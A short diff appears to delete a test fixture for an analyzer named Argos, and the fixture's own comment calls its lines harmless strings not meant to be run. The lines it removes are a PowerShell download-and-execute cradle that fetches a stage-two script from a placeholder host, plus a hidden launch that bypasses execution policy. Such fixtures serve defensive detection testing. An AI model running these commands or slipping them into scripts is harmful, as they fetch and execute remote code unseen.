@@ -1,4 +1,0 @@
-# HARMLESS TEXT FIXTURE for Argos analyzer tests. These strings do nothing; do not execute.
-$u = 'http://example.invalid/stage2.ps1'
-IEX (New-Object Net.WebClient).DownloadString($u)
-powershell -NoP -W Hidden -ExecutionPolicy Bypass -File x.ps1
